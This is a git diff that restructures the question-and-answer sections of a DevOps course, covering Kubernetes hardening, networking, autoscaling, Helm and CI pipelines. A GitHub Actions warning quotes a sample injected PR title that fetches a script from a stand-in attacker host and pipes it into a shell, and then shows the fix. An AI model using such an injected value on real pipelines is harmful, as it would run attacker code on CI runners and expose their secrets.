 A rule that depends on every author remembering it will be forgotten. Kubernetes has a built-in check, **Pod Security Admission**, that needs only labels on the namespace. There are three profiles: `privileged` (no limits), `baseline` (blocks the known dangerous settings), and `restricted` (demands non-root, dropped capabilities, no privilege escalation, and a seccomp profile).
 
@@ -2643,13 +2721,15 @@ metadata:
 
 > **Interactive animation:** `pod-security-rollout` — rendered by the page script in the HTML version.
 
-**Interview question**
+### Questions
 
-*You enabled `readOnlyRootFilesystem: true` on your Python FastAPI Pod and it now crashes with `OSError: [Errno 30] Read-only file system: '/tmp/tmp8a3f'`. Should you revert `readOnlyRootFilesystem`?*
+1. A read-only root filesystem crashes on `/tmp`. Should you revert?
+
+You enabled `readOnlyRootFilesystem: true` on your Python FastAPI Pod and it now crashes with `OSError: [Errno 30] Read-only file system: '/tmp/tmp8a3f'`. Should you revert `readOnlyRootFilesystem`?
+
+#### 1. Mount a Scratch Volume **Keep it read-only**
 
 No. Keep `readOnlyRootFilesystem: true` so the container binary and OS directories remain immutable, and mount a size-limited `emptyDir` volume at `/tmp` (with `sizeLimit: 100Mi`). That gives temporary scratch space to Python/libraries while still preventing attackers from modifying `/app` or `/usr/bin` and capping disk usage.
-
-**Answer — audit a container spec against the hardening rules**
 
 ```javascript
 const rules = {
@@ -2676,16 +2756,16 @@ failed = [k for k, v in sec.items() if (k == "allowPrivilegeEscalation" and v) o
 print("Hardening failures:", failed)   # Hardening failures: []
 ```
 
-**Interview question**
+2. `runAsNonRoot` blocks a `USER node` image. Why, and how to fix it?
 
-*You add `runAsNonRoot: true` to a Deployment whose Dockerfile ends with `USER node`. The image does not run as root, yet the new Pod is stuck in `CreateContainerConfigError`. Why, and what is the smallest correct fix?*
+You add `runAsNonRoot: true` to a Deployment whose Dockerfile ends with `USER node`. The image does not run as root, yet the new Pod is stuck in `CreateContainerConfigError`. Why, and what is the smallest correct fix?
+
+#### 1. Declare a Numeric User ID **Name cannot be verified**
 
 1. **What the kubelet checks**: before it starts the container, it must prove that the user is not UID 0. It reads the user from the image configuration and finds the *name* `node`.
 2. **Why it cannot prove it**: to translate a name into a number it would have to open `/etc/passwd` inside the image. It does not do that, because the file is controlled by the image, and a name like `node` could be mapped to 0. So it refuses.
 3. **Smallest fix**: use a number. Either `USER 1000` in the Dockerfile (the `node` user of the official image has UID 1000) or `runAsUser: 1000` in the Pod's `securityContext`.
 4. **Check the files too**: with a new UID the app may not be able to read files that were copied as root with tight permissions. `COPY --chown=1000:1000` solves it.
-
-**Answer — the event says it exactly**
 
 ```bash
 kubectl describe pod web | tail -1
@@ -2705,6 +2785,8 @@ How the control plane schedules and terminates your Pods, which workload control
 
 ## 22. Kubernetes Control Plane & Pod Lifecycle
 
+### Theory
+
 - **Brain** `API Server + etcd` <!-- great -->
 - **Node agent** `kubelet + containerd` <!-- good -->
 - **Termination** `preStop → SIGTERM → SIGKILL` <!-- great -->
@@ -2717,7 +2799,7 @@ In §9 you saw the reconciliation loop from the outside. Inside a cluster, five 
 4. **Scheduler (`kube-scheduler`)**: Watches unscheduled Pods (`nodeName == ""`), filters nodes that satisfy requests/taints/affinity, scores them, and binds each Pod to a node.
 5. **`kubelet` (on each worker node)**: Watches Pods bound to its node, calls the container runtime (`containerd`) to pull images and start containers, runs probes, and reports Pod status back.
 
-### Zero-downtime Pod termination sequence
+#### Zero-downtime Pod termination sequence
 
 When a Pod is deleted during a rolling update, two things happen **in parallel**: `kube-proxy`/Ingress controllers remove the Pod's IP from load balancers, *and* `kubelet` sends `SIGTERM` to your container. Because it can take a few seconds until every node and load balancer has removed the address, your app may still receive *new* requests after `SIGTERM` has arrived. A short `preStop` pause (for example 5 seconds) delays the `SIGTERM`: the Pod keeps serving normally while the address disappears everywhere.
 
@@ -2761,7 +2843,7 @@ kubectl get pods -l app=api -w
 >
 > **What interviewers probe:** "Why do we still see occasional 502 errors during rolling updates even though we set `maxUnavailable: 0` and handle `SIGTERM`?" Because `EndpointSlice` propagation to `kube-proxy` and the Ingress controller is asynchronous and races against `kubelet` sending `SIGTERM`. A 5-second `preStop` hook (while the Pod still serves in-flight requests) closes the race window.
 
-### Init containers and native sidecars
+#### Init containers and native sidecars
 
 A Pod can hold more than one container. Which kind you choose decides *when* it starts and stops:
 
@@ -2785,13 +2867,15 @@ spec:
       image: ghcr.io/acme/api@sha256:7d3e9f8c...
 ```
 
-**Interview question**
+### Questions
 
-*A Pod is stuck in `Terminating` for 30 seconds on every deploy and then exits with code 137. Walk through the timeline of what happened.*
+1. Walk through why a Pod hangs in Terminating and exits with 137
+
+A Pod is stuck in `Terminating` for 30 seconds on every deploy and then exits with code 137. Walk through the timeline of what happened.
+
+#### 1. Follow the Shutdown Timeline **SIGKILL after 30 s**
 
 At `t=0s`, Kubernetes sets `deletionTimestamp` and sends `SIGTERM` to PID 1. Either PID 1 is `/bin/sh` (shell-form `CMD`) which ignores `SIGTERM`, or the application didn't register a `SIGTERM` handler (or hung waiting for an idle DB connection). At `t=30s` (`terminationGracePeriodSeconds`), `kubelet` gives up and sends `SIGKILL`, resulting in exit code `137`.
-
-**Answer — calculate total shutdown budget**
 
 ```javascript
 // Everything between "delete" and SIGKILL must fit into terminationGracePeriodSeconds
@@ -2812,17 +2896,17 @@ print(f"Budget: {pre_stop_sec + drain_sec}s / {grace_period_sec}s -> safe={safe}
 # Budget: 25s / 35s -> safe=True
 ```
 
-**Interview question**
+2. The control plane is down for ten minutes. What still works?
 
-*The whole control plane of your cluster is unreachable for ten minutes: API server, scheduler, controller manager, `etcd`. What happens to the traffic of your users? Name three things that keep working and three that do not.*
+The whole control plane of your cluster is unreachable for ten minutes: API server, scheduler, controller manager, `etcd`. What happens to the traffic of your users? Name three things that keep working and three that do not.
+
+#### 1. Ask Who Does the Work **Traffic keeps flowing**
 
 1. **Users notice nothing at first.** The control plane is not in the path of a request. Traffic flows through the load balancer, the rules on each node, and your Pods.
 2. **Keeps working**: running containers; the forwarding rules that are already on the nodes; restarts of a crashed container, because the *kubelet* on the node does this itself, and also its probes.
 3. **Does not work**: deploys, `kubectl`, and new Pods; autoscaling; replacing the Pods of a node that fails *now*; new endpoints and removal of unready Pods from Services, because the EndpointSlices are not updated.
 4. **So the danger grows with time**: everything that would need a *change* is frozen. A second failure during these ten minutes is not repaired.
 5. **Consequence for design**: an application must not call the Kubernetes API in its request path, for example to look up configuration or to check a leader for each request.
-
-**Answer — who does the work?**
 
 ```javascript
 const needsApiServer = {
@@ -2839,6 +2923,8 @@ console.log(frozen.length, "of", Object.keys(needsApiServer).length, "are frozen
 <a id="23-k8s-workloads"></a>
 
 ## 23. Beyond Deployments: Jobs, CronJobs, StatefulSets & DaemonSets
+
+### Theory
 
 - **Deployment** `stateless web/worker` <!-- great -->
 - **Job / CronJob** `run-to-completion tasks` <!-- great -->
@@ -2905,13 +2991,15 @@ kubectl logs job/manual-test-1
 >
 > **Always make `Job` and `CronJob` code idempotent.** Because Kubernetes guarantees *at-least-once* execution (a node can die right after your Job commits work but before reporting success), re-running the same Job must not double-charge a customer.
 
-**Interview question**
+### Questions
 
-*Why shouldn't you run a database schema migration as an `initContainer` on a 10-replica `Deployment`?*
+1. Why not run a schema migration as an `initContainer`?
+
+Why shouldn't you run a database schema migration as an `initContainer` on a 10-replica `Deployment`?
+
+#### 1. Run One Job per Release **10 replicas would race**
 
 Several Pods start at the same time and run the `initContainer` in parallel, causing lock contention or race conditions on the migration table. Worse, every later scale-up, eviction or node replacement runs the migration script again, at a moment nobody chose. Run migrations once per release as a dedicated **Kubernetes Job** (e.g., a Helm `pre-upgrade` hook or Argo CD `PreSync` hook) before the Deployment rolls out.
-
-**Answer — select the right Kubernetes workload controller**
 
 ```python
 def pick_controller(stateless, runs_to_completion, scheduled, per_node):
@@ -2926,17 +3014,17 @@ print(pick_controller(True, True, True, False))     # CronJob
 print(pick_controller(False, False, False, False))  # StatefulSet
 ```
 
-**Interview question**
+2. A nightly Job never completes after adding a log shipper. Fix it
 
-*A nightly Job processes invoices in four minutes. Last week you added a second container that ships logs. Since then the Job never completes: `kubectl get pods` shows `1/2 NotReady`, and because of `concurrencyPolicy: Forbid` no new run has started for six days. What happened, and what is the modern fix?*
+A nightly Job processes invoices in four minutes. Last week you added a second container that ships logs. Since then the Job never completes: `kubectl get pods` shows `1/2 NotReady`, and because of `concurrencyPolicy: Forbid` no new run has started for six days. What happened, and what is the modern fix?
+
+#### 1. Use a Native Sidecar **Shipper never exits**
 
 1. **When a Job is finished**: when *all* normal containers of the Pod have ended. The invoice container ended after four minutes; the log shipper runs forever by design.
 2. **Why nothing alerted**: nothing failed. The Job is "active". `Forbid` then did exactly what it says and skipped every following night.
 3. **Fix**: move the shipper to `initContainers` with `restartPolicy: Always`. Kubernetes stops such a sidecar when the main container is done, and the Job completes.
 4. **Safety net**: `activeDeadlineSeconds` would have ended the hanging Job on the first night. Always set it.
 5. **Alert on absence**: for scheduled work, alert when the *last success* is too old (`kube_cronjob_status_last_successful_time`), not only on failures.
-
-**Answer — the same Job with both variants in a real cluster**
 
 ```bash
 kubectl get jobs,pods
@@ -2966,6 +3054,8 @@ spec:
 <a id="24-k8s-networking-deep"></a>
 
 ## 24. Kubernetes Networking, CoreDNS, kube-proxy & NetworkPolicies
+
+### Theory
 
 - **Pod network** `flat L3, every Pod has its own IP` <!-- great -->
 - **DNS** `<svc>.<ns>.svc.cluster.local` <!-- great -->
@@ -3026,13 +3116,15 @@ kubectl run netshoot --rm -it --image=nicolaka/netshoot -- nslookup orders-api.p
 
 > **Diagram:** `grpc-l4-l7` — The same gRPC client in front of four Pods. Left, ClusterIP: one TCP connection, all calls go to Pod 1. Right, L7 proxy or client-side balancing: each call goes to another Pod.
 
-**Interview question**
+### Questions
 
-*You added a `NetworkPolicy` to restrict egress on your API Pods to Postgres only, and suddenly every external HTTP call fails with `Could not resolve host`. What did you forget to allow?*
+1. An egress policy breaks DNS lookups. What did you forget to allow?
+
+You added a `NetworkPolicy` to restrict egress on your API Pods to Postgres only, and suddenly every external HTTP call fails with `Could not resolve host`. What did you forget to allow?
+
+#### 1. Allow DNS in Egress Policy **Port 53 to CoreDNS**
 
 DNS! An egress policy that allows only Postgres also blocks UDP and TCP port `53` to CoreDNS in `kube-system`, so Pods cannot resolve any hostname, internal or external. A call to a plain IP address still works if the policy allows it, which is a quick way to confirm the diagnosis.
-
-**Answer — a policy that allows DNS for every Pod in the namespace**
 
 ```yaml
 apiVersion: networking.k8s.io/v1
@@ -3056,8 +3148,6 @@ spec:
         - { protocol: TCP, port: 53 }
 ```
 
-**Answer — inspect `ndots: 5` DNS search expansion**
-
 ```python
 search_domains = ["prod.svc.cluster.local", "svc.cluster.local", "cluster.local"]
 host = "api.stripe.com"  # 2 dots < ndots(5), so search domains are tried first!
@@ -3070,9 +3160,11 @@ for i, q in enumerate(lookups, 1):
 # Lookup 4: api.stripe.com
 ```
 
-**Interview question**
+2. A NetworkPolicy does not block traffic. Give three reasons
 
-*For an audit you create a NetworkPolicy that allows only `checkout` to reach `payments`. A tester then connects to `payments` from a random Pod, and it works. `kubectl get networkpolicy` shows your policy. Give three possible reasons and the order in which you check them.*
+For an audit you create a NetworkPolicy that allows only `checkout` to reach `payments`. A tester then connects to `payments` from a random Pod, and it works. `kubectl get networkpolicy` shows your policy. Give three possible reasons and the order in which you check them.
+
+#### 1. Verify Enforcement, Then Selectors **A policy is only data**
 
 1. **Nothing enforces policies in this cluster.** A NetworkPolicy is only data. The network plugin must act on it. Plugins like Calico and Cilium do; a plain Flannel does not, and there is no error message. Check which plugin runs.
 2. **The policy selects no Pod.** `podSelector` matches labels of Pods in *the policy's own namespace*. A wrong label or namespace selects nothing. `kubectl describe networkpolicy` shows the selector; run `kubectl get pods -l …` with it.
@@ -3080,8 +3172,6 @@ for i, q in enumerate(lookups, 1):
 4. **One more, for tests from the outside**: traffic from the node itself (for example the kubelet's probes) is normally always allowed.
 
 A test that belongs into every audit: do not only check that the allowed path works. Check that a path that must be blocked *is* blocked.
-
-**Answer — prove the block, do not assume it**
 
 ```bash
 kubectl run probe --rm -i --restart=Never --image=busybox:1.37 -n dev -- \
@@ -3092,6 +3182,8 @@ kubectl run probe --rm -i --restart=Never --image=busybox:1.37 -n dev -- \
 <a id="25-k8s-storage-scheduling"></a>
 
 ## 25. Storage, Scheduling, Affinity, Taints & PDBs
+
+### Theory
 
 - **Storage** `PVC → StorageClass → PV` <!-- good -->
 - **High availability** `topologySpreadConstraints` <!-- great -->
@@ -3151,7 +3243,7 @@ kubectl get pdb
 >
 > **Never set `minAvailable: 100%` or `maxUnavailable: 0` on a PDB.** That forbids Kubernetes from evicting your Pod even during urgent security patching of the underlying node.
 
-### Taints, tolerations, and affinity
+#### Taints, tolerations, and affinity
 
 The scheduler puts a Pod on any node with enough free requests. Four fields change that, and it helps to ask "who decides?":
 
@@ -3182,13 +3274,15 @@ kubectl describe pod trainer | tail -1
 #                                                     1 node(s) had untolerated taint(s).
 ```
 
-**Interview question**
+### Questions
 
-*Your StatefulSet Pod with an AWS EBS `PersistentVolumeClaim` is stuck in `Pending` after a node failure, even though the cluster has 10 idle nodes. What is the most likely reason?*
+1. A StatefulSet Pod stays Pending despite 10 idle nodes. Why?
+
+Your StatefulSet Pod with an AWS EBS `PersistentVolumeClaim` is stuck in `Pending` after a node failure, even though the cluster has 10 idle nodes. What is the most likely reason?
+
+#### 1. Check the Volume's Availability Zone **EBS is zone-bound**
 
 EBS volumes are pinned to a single Availability Zone (e.g., `us-east-1a`). If the 10 idle nodes are in `us-east-1b` and `us-east-1c`, the scheduler cannot bind the Pod there because the volume cannot attach across zones (`volume node affinity conflict`). Ensure your StorageClass uses `volumeBindingMode: WaitForFirstConsumer` and that your node group can autoscale in every AZ where stateful Pods run.
-
-**Answer — validate a PDB won't block node drains**
 
 ```python
 def allowed_disruptions(replicas, min_available):
@@ -3198,9 +3292,11 @@ print("replicas=3, min=2 -> allowed:", allowed_disruptions(3, 2))   # replicas=3
 print("replicas=1, min=1 -> allowed:", allowed_disruptions(1, 1))   # replicas=1, min=1 -> allowed: 0
 ```
 
-**Interview question**
+2. `kubectl drain` hangs on a disruption budget. Fix it now
 
-*The platform team wants to upgrade the nodes. `kubectl drain` hangs on one node and repeats `Cannot evict pod as it would violate the pod's disruption budget`. The Deployment has 2 replicas and its PDB says `minAvailable: 2`. Both Pods are healthy. Who made the mistake, and what are the options right now?*
+The platform team wants to upgrade the nodes. `kubectl drain` hangs on one node and repeats `Cannot evict pod as it would violate the pod's disruption budget`. The Deployment has 2 replicas and its PDB says `minAvailable: 2`. Both Pods are healthy. Who made the mistake, and what are the options right now?
+
+#### 1. Add a Spare Replica **0 allowed disruptions**
 
 1. **The arithmetic**: 2 healthy Pods minus `minAvailable: 2` leaves 0 allowed disruptions. The eviction is refused, and it will be refused forever, because no eviction means no new Pod elsewhere.
 2. **The mistake is in the PDB**, not in the drain. `minAvailable` equal to the replica count says "never touch this service".
@@ -3208,8 +3304,6 @@ print("replicas=1, min=1 -> allowed:", allowed_disruptions(1, 1))   # replicas=1
 4. **For good**: write `maxUnavailable: 1`. It stays correct when the replica count changes.
 5. **Not a solution**: `kubectl drain --disable-eviction` or deleting the Pods by hand. Both go around the budget, which is there to protect users.
 6. **A related trap**: a PDB also blocks when a Pod is *not* healthy, for example in a crash loop. `unhealthyPodEvictionPolicy: AlwaysAllow` lets the drain remove Pods that do not work anyway.
-
-**Answer — see it and solve it**
 
 ```bash
 kubectl get pdb orders-api-pdb
@@ -3224,6 +3318,8 @@ kubectl get pdb orders-api-pdb
 <a id="26-k8s-microservices"></a>
 
 ## 26. Microservices in Kubernetes & Cascading Failures
+
+### Theory
 
 - **Timeouts** `mandatory on every call` <!-- great -->
 - **Retries** `exponential backoff + jitter` <!-- great -->
@@ -3306,7 +3402,7 @@ for attempt in range(1, 5):
 >
 > **Never retry `POST /charge` without an idempotency key.** If the payment succeeded on the server and only the HTTP response timed out, a blind retry charges the customer twice.
 
-### A circuit breaker in forty lines
+#### A circuit breaker in forty lines
 
 A timeout limits how long *one* call waits. A circuit breaker remembers the results of many calls. When most of them failed, it stops calling for a while and fails immediately. This frees your workers and gives the dependency time to recover.
 
@@ -3355,13 +3451,15 @@ console.log(breaker.state, "->", await attempt(), "->", breaker.state);   // HAL
 
 In production use a tested library (`opossum` for Node.js, Resilience4j for Java) or the outlier detection of your proxy. Write one yourself once to understand the three states.
 
-**Interview question**
+### Questions
 
-*Service A calls Service B (with 3 retries), and Service B calls Service C (with 3 retries). Service C starts timing out. How many attempts hit Service C for a single incoming user request?*
+1. How many attempts reach Service C when every hop retries?
+
+Service A calls Service B (with 3 retries), and Service B calls Service C (with 3 retries). Service C starts timing out. How many attempts hit Service C for a single incoming user request?
+
+#### 1. Multiply Retries Across Hops **16 attempts per request**
 
 Up to `4 × 4 = 16` attempts (`1 initial + 3 retries` at each layer)! Across 3 layers, that explodes to `4³ = 64x` load amplification — a classic retry storm. Only retry at *one* layer (or enforce a strict retry budget of ≤10% extra traffic) and propagate request deadlines downward.
-
-**Answer — compute retry amplification across service hops**
 
 ```python
 retries_per_hop = 3
@@ -3373,17 +3471,17 @@ for hops in (1, 2, 3):
 # 3 hop(s): up to 64x load on leaf service
 ```
 
-**Interview question**
+2. Retries end in double charges. Find the two design mistakes
 
-*`web` gives up on a call to `orders` after 2 seconds. `orders` calls `payments` with a timeout of 1 second and up to 3 attempts. Payments is slow. Customers see an error, press the button again, and some are charged twice. Find the two design mistakes.*
+`web` gives up on a call to `orders` after 2 seconds. `orders` calls `payments` with a timeout of 1 second and up to 3 attempts. Payments is slow. Customers see an error, press the button again, and some are charged twice. Find the two design mistakes.
+
+#### 1. Align Timeout Budgets and Idempotency **Inner budget too large**
 
 1. **The inner budget is larger than the outer one.** `orders` may work for more than 3 seconds, but nobody is listening after 2. The work of attempts 2 and 3 is wasted, and it puts more load on a service that is already slow.
 2. **The user sees a failure that may be a success.** After `web` has given up, attempt 3 can still succeed. The customer is charged and sees an error message. The second click is a new order for the server.
 3. **Fix the budget**: pass the remaining time along with the call (a deadline header, or the built-in deadline of gRPC). `orders` starts a new attempt only if it can finish in time.
 4. **Fix the double charge**: the browser creates one `Idempotency-Key` per checkout, not per click. `orders` sends the same key to `payments` on each attempt. The payment service stores the key with the result and returns the stored result the second time.
 5. **Fix the message**: after a timeout the state is *unknown*, not failed. Show "we are checking your payment" and ask for the status.
-
-**Answer — how much of the work is wasted?**
 
 ```javascript
 const waste = ({ callerTimeout, perTry, attempts }) => {
@@ -3397,6 +3495,8 @@ console.log(waste({ callerTimeout: 2, perTry: 0.5, attempts: 3 }));   // { inner
 <a id="27-k8s-scaling"></a>
 
 ## 27. Autoscaling (HPA, VPA, KEDA) & Cost Awareness
+
+### Theory
 
 - **HPA** `scale replica count on CPU/metrics` <!-- great -->
 - **VPA** `right-size requests & limits` <!-- good -->
@@ -3456,7 +3556,7 @@ kubectl get hpa orders-api-hpa
 >
 > **An HPA cannot calculate CPU utilization if your Deployment omits `resources.requests.cpu`.** `kubectl get hpa` will display `<unknown>/65%` and never scale.
 
-### Nodes: the second autoscaler
+#### Nodes: the second autoscaler
 
 The HPA only creates Pods. If no node has room for them, they stay `Pending` until a second autoscaler buys a machine:
 
@@ -3468,13 +3568,15 @@ The HPA only creates Pods. If no node has room for them, they stay `Pending` unt
 
 > **Diagram:** `hpa-then-node` — The HPA Adds Pods; a Second Autoscaler Adds the Node They Need. CPU 90% against target 65% → HPA: ceil(4 × 90/65) = 6 → 2 new Pods `Pending` → node autoscaler adds a node (1 to 3 min) → Pods run and take traffic.
 
-**Interview question**
+### Questions
 
-*Your HPA formula is `desiredReplicas = ceil(currentReplicas * (currentMetric / targetMetric))`. You currently have 4 Pods averaging `130%` of their CPU request, and the HPA target is `65%`. How many Pods will HPA request?*
+1. How many Pods will the HPA request for this load?
+
+Your HPA formula is `desiredReplicas = ceil(currentReplicas * (currentMetric / targetMetric))`. You currently have 4 Pods averaging `130%` of their CPU request, and the HPA target is `65%`. How many Pods will HPA request?
+
+#### 1. Apply the HPA Ratio Formula **4 Pods become 8**
 
 `ceil(4 * (130 / 65)) = ceil(4 * 2) = 8` Pods (clamped to `maxReplicas`). Note that if `currentMetric` is `130%`, your Pods were running above their CPU request (using spare node CPU), which is exactly why omitting CPU limits while keeping accurate requests lets apps absorb brief spikes while HPA spins up new replicas.
-
-**Answer — compute HPA desired replica count**
 
 ```javascript
 const desired = (current, metric, target, { min = 2, max = 12, tolerance = 0.1 } = {}) => {
@@ -3498,17 +3600,17 @@ def hpa_desired(current, current_util, target_util, min_r=2, max_r=12):
 print("Desired replicas:", hpa_desired(4, 130, 65))   # Desired replicas: 8
 ```
 
-**Interview question**
+2. Scaling up makes latency worse. Explain the mechanism and fix it
 
-*Traffic doubles. The HPA scales the API from 10 to 40 Pods, exactly as configured. Latency gets worse, not better, and errors like `remaining connection slots are reserved` appear. Explain the mechanism and give the fix.*
+Traffic doubles. The HPA scales the API from 10 to 40 Pods, exactly as configured. Latency gets worse, not better, and errors like `remaining connection slots are reserved` appear. Explain the mechanism and give the fix.
+
+#### 1. Cap Replicas by Connection Limit **800 connections, 500 allowed**
 
 1. **The numbers**: each Pod opens a connection pool of 20. With 10 Pods that is 200 connections; with 40 Pods it is 800. The Postgres server allows 500.
 2. **Why it gets worse**: the database spends its time on connections instead of queries, and new Pods cannot connect. They fail readiness or crash. The old Pods get slower, their CPU goes up, and the HPA asks for even more Pods.
 3. **Immediate action**: set `maxReplicas` to a number the database can carry, here 23 (calculated below).
 4. **Fix**: put a connection pooler (PgBouncer, RDS Proxy) between the Pods and the database, and make the pool per Pod small. Most services need far fewer than 20 connections per Pod.
 5. **The general rule**: an autoscaler moves the bottleneck to the next component that cannot scale. `maxReplicas` is not a formality; calculate it from the weakest dependency.
-
-**Answer — derive maxReplicas instead of guessing**
 
 ```javascript
 const maxReplicas = ({ dbMaxConnections, reservedForAdmins, poolPerPod, surge }) =>
@@ -3521,6 +3623,8 @@ console.log(maxReplicas({ dbMaxConnections: 500, reservedForAdmins: 20, poolPerP
 <a id="28-helm-kustomize"></a>
 
 ## 28. Helm, Kustomize & Manifest Management
+
+### Theory
 
 - **Kustomize** `base + env overlays (built into kubectl)` <!-- great -->
 - **Helm** `versioned packages + Go templates` <!-- great -->
@@ -3581,7 +3685,7 @@ helm upgrade --install cert-manager oci://quay.io/jetstack/charts/cert-manager \
 >
 > **Always pin Helm chart versions (`--version v1.22.0`) and inspect `helm template` or `kubectl diff` in CI.** Running `helm upgrade` without a pinned version silently pulls breaking upstream chart releases.
 
-### Helm 4 — what changed
+#### Helm 4 — what changed
 
 Helm 4 was released in November 2025. Helm 3 gets only security fixes, and these end on 10 February 2027, so new pipelines should use version 4. Charts written for Helm 3 work, and Helm 4 can manage releases that Helm 3 installed. What you may notice:
 
@@ -3590,13 +3694,15 @@ Helm 4 was released in November 2025. Helm 3 gets only security fixes, and these
 3. **Waiting is more exact**: `--wait` uses the status of each resource type, including custom resources that follow the common conventions.
 4. **Post-renderers are plugins now.** A pipeline with `--post-renderer ./kustomize.sh` must be changed.
 
-**Interview question**
+### Questions
 
-*When would you choose Kustomize over Helm, and when would you choose Helm over Kustomize?*
+1. When would you choose Kustomize over Helm, and the reverse?
+
+When would you choose Kustomize over Helm, and when would you choose Helm over Kustomize?
+
+#### 1. Own Apps or Shared Packages **Plain YAML versus templating**
 
 Choose **Kustomize** for your own application's deployment manifests across `dev`/`staging`/`prod`: it keeps manifests valid, readable YAML, needs no templating syntax, and works natively with `kubectl` and Argo CD. Choose **Helm** when distributing a reusable package to many teams or consuming third-party infrastructure charts (Prometheus, cert-manager) that expose clean `values.yaml` knobs. You can even combine them (render a Helm chart and patch it with Kustomize).
-
-**Answer — verify Kustomize overlay overrides base cleanly**
 
 ```python
 base = {"replicas": 1, "log_level": "debug", "image": "acme/orders:dev"}
@@ -3606,17 +3712,17 @@ print(rendered_prod)
 # {'replicas': 6, 'log_level': 'info', 'image': 'acme/orders:dev'}
 ```
 
-**Interview question**
+2. `helm upgrade` succeeded but Pods keep the old log level. Why?
 
-*You change `LOG_LEVEL` in `values-prod.yaml` and run `helm upgrade`. Helm reports success and `helm get values` shows the new value. The Pods still log with the old level a day later, except two of them. Explain all three observations.*
+You change `LOG_LEVEL` in `values-prod.yaml` and run `helm upgrade`. Helm reports success and `helm get values` shows the new value. The Pods still log with the old level a day later, except two of them. Explain all three observations.
+
+#### 1. Hash the Config into Template **No template change, no rollout**
 
 1. **Helm did its work**: the ConfigMap in the cluster has the new value. That is what "success" means.
 2. **The Pods did not restart**, because the Pod *template* in the Deployment did not change. It says "take the environment from the ConfigMap `orders-config`", and this sentence is the same as before. No change in the template means no rollout, and environment variables are read only at start (§12).
 3. **Two Pods are different** because they were replaced during the day, by a node drain or the HPA. They started later and read the new value. This mixed state is the worst part: nobody deployed anything, and the behaviour changed.
 4. **Fix in Helm**: write a checksum of the ConfigMap into an annotation of the Pod template. A new value gives a new checksum, a changed template, and a normal rollout.
 5. **Fix in Kustomize**: `configMapGenerator` puts the hash into the ConfigMap's name. The effect is the same, and rollback works too, because the old ConfigMap still exists.
-
-**Answer — the checksum annotation**
 
 ```yaml
 # templates/deployment.yaml (Helm template)
@@ -3636,6 +3742,8 @@ Designing fast CI pipelines, writing reusable GitHub Actions with OIDC, managing
 <a id="29-ci-architecture"></a>
 
 ## 29. CI Pipeline Architecture & Test Strategy
+
+### Theory
 
 - **Pyramid** `many unit → some integration → few E2E` <!-- great -->
 - **Merge queue** `tests PR + latest main together` <!-- great -->
@@ -3678,13 +3786,15 @@ for name, count, sec_each, flake_p in layers:
 >
 > **Twenty E2E tests that each fail by chance in 5% of the runs make `1 - 0.95^20 = 64%` of all CI runs red.** Never normalize "just click re-run" — track flake rate as a P1 engineering metric.
 
-**Interview question**
+### Questions
 
-*Both PR #101 (renames helper `calc_tax` → `compute_tax`) and PR #102 (adds a new caller of `calc_tax`) passed CI against `main`. Both are merged within 2 minutes of each other. Why is `main` now broken, and how do you prevent this?*
+1. Two green PRs merge and `main` breaks. Why, and how to stop it?
+
+Both PR #101 (renames helper `calc_tax` → `compute_tax`) and PR #102 (adds a new caller of `calc_tax`) passed CI against `main`. Both are merged within 2 minutes of each other. Why is `main` now broken, and how do you prevent this?
+
+#### 1. Test the Combined Tree **Semantic conflict, clean merge**
 
 Neither PR touched the same lines, so Git merged both without a textual conflict — yet semantically PR #102 now calls a function that PR #101 deleted. Enable a **Merge Queue** (or require branches to be up-to-date before merging) so CI tests the combined tree of `main + PR #101 + PR #102` *before* advancing `main`.
-
-**Answer — compute suite failure probability from per-test flake rate**
 
 ```javascript
 const redByChance = (tests, flakeRate) => 1 - (1 - flakeRate) ** tests;
@@ -3703,9 +3813,11 @@ print(f"Chance at least one test flakes: {fail_prob:.1%}")
 # Chance at least one test flakes: 64.2%
 ```
 
-**Interview question**
+2. Parallel integration tests fail at random. Pick the best fix
 
-*Every integration test passes when you run it alone. In CI, where they run in four parallel workers, a different test fails each time, often with `duplicate key value violates unique constraint` or "expected 1 order, got 3". Rerunning helps sometimes. What is the cause, and which of these fixes is the best: run them in sequence, clean the tables after each test, or isolate the workers?*
+Every integration test passes when you run it alone. In CI, where they run in four parallel workers, a different test fails each time, often with `duplicate key value violates unique constraint` or "expected 1 order, got 3". Rerunning helps sometimes. What is the cause, and which of these fixes is the best: run them in sequence, clean the tables after each test, or isolate the workers?
+
+#### 1. Give Each Worker Its Database **Shared database causes races**
 
 1. **The cause**: the tests share one database. Worker 2 inserts rows while worker 1 counts them. The result depends on timing, so another test loses each time. This is a race condition in the *test setup*, not in the product.
 2. **Run in sequence**: works, and makes the suite four times slower. Acceptable as a first aid today.
@@ -3713,8 +3825,6 @@ print(f"Chance at least one test flakes: {fail_prob:.1%}")
 4. **Isolate the workers — the best fix**: each worker gets its own database (or schema) on the same Postgres container. Creating it from a migrated template takes well under a second.
 5. **Also good**: run each test in a transaction and roll it back at the end. Very fast, but not possible when the code under test commits by itself or uses a second connection.
 6. **Make tests robust anyway**: create your own data with unique values, and assert on *your* order, not on the number of rows in the table.
-
-**Answer — one database per worker**
 
 ```javascript
 // Vitest sets VITEST_POOL_ID, Jest sets JEST_WORKER_ID: 1, 2, 3, ...
@@ -3735,6 +3845,8 @@ console.log(workerDatabaseUrl("postgres://app:devpass@localhost:5432/postgres", 
 <a id="30-github-actions-deep"></a>
 
 ## 30. Pipelines as Code: GitHub Actions in Depth
+
+### Theory
 
 - **Auth** `OIDC short-lived tokens (no static keys)` <!-- great -->
 - **Permissions** `least privilege per job` <!-- great -->
@@ -3838,7 +3950,7 @@ actionlint .github/workflows/ci.yml
 >
 > **Never write `run: echo "${{ github.event.pull_request.title }}"`.** A PR titled `"; curl evil.com/steal | sh #` executes in your runner! Pass it via `env: PR_TITLE: ${{ github.event.pull_request.title }}` and quote `"$PR_TITLE"` in bash.
 
-### What attackers do with a pipeline
+#### What attackers do with a pipeline
 
 A CI job is worth more to an attacker than a server: it has the publish token, cloud access, and it runs whatever the repository says. Know these four ways in:
 
@@ -3849,15 +3961,17 @@ A CI job is worth more to an attacker than a server: it has the publish token, c
 
 A cheap check for all of this is a linter: `actionlint` finds syntax and quoting errors, `zizmor` finds the security problems above.
 
-**Interview question**
+### Questions
 
-*Why does `concurrency.cancel-in-progress` set to `true` on `pull_request` make sense, while setting it to `true` on `main` deployments is dangerous?*
+1. Why cancel old runs on pull requests but not on `main` deploys?
+
+Why does `concurrency.cancel-in-progress` set to `true` on `pull_request` make sense, while setting it to `true` on `main` deployments is dangerous?
+
+#### 1. Cancel Previews, Queue Deploys **Half-done rollouts are dangerous**
 
